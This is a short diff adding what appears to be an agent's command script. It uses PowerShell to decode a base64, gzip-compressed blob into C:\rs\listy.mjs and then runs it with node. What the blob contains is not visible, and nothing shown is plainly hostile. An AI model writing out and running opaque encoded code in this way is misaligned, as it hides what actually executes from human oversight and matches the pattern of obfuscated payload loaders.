@@ -1,0 +1,9 @@
+bez-zrzutu
+limit 600
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\listy.mjs') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICG19N2sCA2xpc3R5Lm1qcwCVVE1z0zAQvedXLAewPDVq2uGUNjDkCAMM094cHxRbdtTIltHK6ddkhl/DD+OXsJKcNKVcmMnElvZp9+3zW52eQmcqCVqhu+ftDcKlNUNX4XvoRCvnlbK/f/6CGbh1BCGYOixEIzuXgRTlGmpl0YHqQEBtJa5jEERXeShtN4KC9PMHkfKC6eREtb2xDh7hY0y1GpSuMIPGmCojNDqhdQbXGTix0hJ2lNy0kPDTkN6zTSalIRxEzjCHr0O7kpb11pQSkQvbbPPzIs1gQcFY4FmQItbc+pN5Meb67hd5spa6l5YTCTdgUmSQJ1ujh1aOCwpYN/Tci/J8x1CXNm45gRs8hki7VVT8aEtUFZU92iB6jRXtM0w/1slIrV64Nc6IL+z2eN8OJSVley0DCCU1UxHsbESh7NBY5FaKauRyj062vBalG1uqlGg6g+oY5UhaEv+YzYCkPx9w3+SYCKVzqmvQ198VezWvopo/DvwjnRsz2E7op65MXVOCGUwzslmr6O18Oh25x4JPCYqJqoG9Ov6OXHWlHiqJLFnJh7fRPKK8UUkKKdTGAot8Su/fBUdNn4FRsbM0BXErlNsbjpXpJOC1JF8R++kFPS5Hi9H7ycnLhBZewzl8gJxzvihIvq20KFlKg7N4hs7LlrxNjLHw5zz+ewb0f1Wk8DgBiDBBdTt5GyeDlZzGEE4gWS6DhZfLaM7l0uLbOAvyTibpxXgatyWdv+JoWsnYXQrz93CXTwuYz+dABA5AcicBRwTzxz6A4PRkgead5y84ofbr9MAwdz7fKN01YyFFxP41OumhnKEDj3EKZ1Byf8FkFJpByB7Ghy4a+uoXx5JtglCJgF5Je4sP92SCZAWVHRrlX0tw9kGWKvEKHthlsP0HP2LntfeUTL7xAHcBwUxbbjb+vOErLSoKnMWADaJN4c0b2OwlTAS5yhcymmxpmqjOp6tvX6lnSzOg6nu2TZ9MRlYmm+1AapT/mTX5vKAmv9DM8+BA9rKMll3j1nAKZ9Pzd6GOv9J4P+CaGeo0aiB4qU3w5G4S7lMWUK3oGXuM4gcjGtgFrQx97D88puCWHgYAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\listy.mjs'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\listy.mjs').Length
+XX
+psu! <<XX
+cd C:\rs; node listy.mjs 3 s2=C:\rs\s2 2>&1 | Out-String -Width 400
+XX
